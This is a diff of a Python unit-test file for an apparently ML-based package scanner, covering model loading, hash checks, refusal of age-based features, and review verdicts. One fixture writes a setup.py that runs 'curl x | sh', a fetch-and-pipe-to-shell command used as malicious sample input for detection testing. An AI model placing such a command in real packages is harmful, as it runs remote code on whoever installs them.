@@ -1,7 +1,7 @@
 """AegisPilot ML v2 (standard library only): the pure forest, model file checks, the two stages, age at scan time, AES zip,
 time limit, the not-installed line (run: python3 tests/test_ml_v2.py).
 
-The pinned-score test needs the released model files (ml-models-v2): it uses AEGIS_ML_TEST_MODELS (a folder with them)
+The pinned-score test needs the released model file of models.json: it uses AEGIS_ML_TEST_MODELS (a folder with them)
 or ~/.aegis/ml/models, and is skipped when neither has files with the SHA-256 of models.json."""
 import datetime
 import gzip
@@ -139,11 +139,11 @@ class PureForest(unittest.TestCase):
                 forest.MAX_JSON_BYTES = old
 
 
-@unittest.skipUnless(released_models(), "released model files (ml-models-v2) not available: set AEGIS_ML_TEST_MODELS")
+@unittest.skipUnless(released_models(), "released model files not available: set AEGIS_ML_TEST_MODELS")
 class PinnedScores(unittest.TestCase):
     def test_pure_equals_sklearn(self):
         d = released_models()
-        fx = json.loads((ROOT / "tests" / "fixtures" / "ml_v2_pinned.json").read_text())
+        fx = json.loads((ROOT / "tests" / "fixtures" / "ml_pypi_pinned.json").read_text())
         models = {k: forest.load(d / m["file"], m["sha256"]) for k, m in SPEC["models"].items()}
         self.assertGreaterEqual(len(fx["items"]), 20)
         for it in fx["items"]:
@@ -256,13 +256,36 @@ class TwoStages(unittest.TestCase):
         self.assertIsNone(r["notes"][0]["contribution"])
         self.assertEqual(r["all_contributions"], [])
 
-    def test_meta_levels(self):
-        for p, want in ((0.95, "review"), (0.92, "note"), (0.5, "pass")):
-            self.scan._cache["meta"] = forest.Forest(forest_json(["n_versions", "age_days"], [tree(1, 100.0, p, p)], 0.9002, 0.9464,
-                                                                 log_features=["n_versions", "age_days"]))
-            r = self.scan.scan("pkg", "1.0", meta_path=str(self.meta_path))
-            self.assertEqual(r["model"], "ml_meta")
-            self.assertEqual(r["level"], want, p)
+    def test_unread_code_gets_no_ml_verdict(self):
+        """The package profile alone never decides: without readable code there is no score and no note."""
+        self.scan._cache["full"] = self.full
+        r = self.scan.scan("pkg", "1.0", meta_path=str(self.meta_path))
+        self.assertTrue(r["skipped"])
+        self.assertNotIn("level", r)
+        self.assertNotIn("ml_score", r)
+
+    def test_a_model_that_reads_the_age_is_refused(self):
+        self.assertEqual(set(F.NOT_MODEL_INPUTS), {"age_days", "n_versions"})
+        saved = self.scan.SPEC, self.scan.MODELS_DIR
+        self.scan._cache.pop("full", None)
+        try:
+            for feats, refused in ((["age_days", "n_py"], True), (["n_versions", "n_py"], True), (["n_py"], False)):
+                data = gz(forest_json(feats, [tree(0, 0.5, 0.0, 0.9)], 0.5, 0.5))
+                (Path(self.tmp.name) / "m.json.gz").write_bytes(data)
+                self.scan.SPEC = {"models": {"full": {"file": "m.json.gz", "sha256": hashlib.sha256(data).hexdigest()}}}
+                self.scan.MODELS_DIR = self.tmp.name
+                if refused:
+                    with self.assertRaises(forest.ModelError):
+                        self.scan._load("full")
+                else:
+                    self.assertEqual(self.scan._load("full").features, ["n_py"])
+                (Path(self.tmp.name) / "m.npz").unlink(missing_ok=True)
+        finally:
+            self.scan.SPEC, self.scan.MODELS_DIR = saved
+
+    def test_the_released_model_list_has_one_model(self):
+        self.assertEqual(set(SPEC["models"]), {"full"})
+        self.assertEqual(set(SPEC["thresholds"]), {"full"})
 
 
 class Scoring(unittest.TestCase):
@@ -282,6 +305,17 @@ class Scoring(unittest.TestCase):
         self.assertGreaterEqual(rs.ml_weight * rev, rs.review_threshold)
         self.assertTrue(rule_engine.ml_reasons({**base, "ml_score": 0.5, "level": "review"})[0].startswith("[ML review]"))
         self.assertTrue(rule_engine.ml_reasons({**base, "ml_score": 0.5, "level": "note"})[0].startswith("[ML note]"))
+
+    def test_a_model_hold_is_named_also_when_the_rules_score_higher(self):
+        import scan_engine as se
+        f = se.ScanFeatures(name="x", version="1", keyword_total=2, keyword_hits={"subprocess.": 2}, maintainer_count=0,
+                            package_age_days=1)
+        f.ml = {"ok": True, "ml_score": 0.313, "ml_score_exact": 0.313, "threshold": 0.3119, "review_threshold": 0.3119,
+                "level": "review", "alert": True, "code_analyzed": True, "reasons": []}
+        v = se.compute_verdict(f)
+        self.assertEqual((v.verdict, f.verdict_rules), ("NEEDS_HUMAN_REVIEW", ["ml_score"]))
+        f.ml["level"] = "note"
+        self.assertEqual((se.compute_verdict(f).verdict, f.verdict_rules), ("ALLOW", []))
 
     def test_verdicts(self):
         import scan_engine as se
@@ -356,7 +390,7 @@ class BridgeAndDisplay(unittest.TestCase):
         return d, fake
 
     def test_timeout_is_no_verdict(self):
-        self.fake_install({"full": b"a", "meta": b"b"})
+        self.fake_install({"full": b"a"})
         real = self.b.subprocess.run
 
         def slow(*a, **k):
@@ -371,12 +405,10 @@ class BridgeAndDisplay(unittest.TestCase):
     def test_subprocess_end_to_end_and_hash_refusal(self):
         """scan.py as the guard runs it (python3 -I, the guard's interpreter), from a copy of guard/ml with a fake
         models.json: a run, then a changed model file refused by scan.py itself."""
-        full = forest_json(["n_versions", "age_days", "setup_process", "n_py"], [tree(3, 0.5, 0.0, 0.9)], 0.2352, 0.2352,
-                           log_features=["n_versions", "age_days", "n_py"])
-        meta = forest_json(["n_versions", "age_days"], [tree(1, 100.0, 0.1, 0.1)], 0.9002, 0.9464)
+        full = forest_json(["setup_process", "n_py"], [tree(1, 0.5, 0.0, 0.9)], 0.2352, 0.2352, log_features=["n_py"])
         code = Path(self.tmp.name) / "code"
         shutil.copytree(ML, code, ignore=shutil.ignore_patterns("__pycache__", "models.json"))
-        d, fake = self.fake_install({"full": gz(full), "meta": gz(meta)})
+        d, fake = self.fake_install({"full": gz(full)})
         (code / "models.json").write_text(json.dumps(fake))
         art = Path(self.tmp.name) / "pkg-1.0.tar.gz"
         art.write_bytes(sdist({"setup.py": "import os\nos.system('curl x | sh')\n"}))
@@ -389,6 +421,9 @@ class BridgeAndDisplay(unittest.TestCase):
         self.assertEqual((r["model"], r["level"]), ("ml_full", "review"), p.stderr)
         # checked on its first read, then kept as NPZ (the .json.gz removed); the next run reads the NPZ
         self.assertTrue((d / "full.npz").is_file() and not (d / "full.json.gz").exists())
+        # the NPZ alone counts as installed: the model is not downloaded a second time
+        self.assertTrue(self.b.installed())
+        self.assertIsNone(self.i.check_models(d))
         p = subprocess.run(cmd, capture_output=True, text=True, timeout=60, cwd=self.tmp.name)
         self.assertEqual(json.loads(p.stdout)["level"], "review", p.stderr)
         # a model file that differs from models.json is refused before it is ever kept
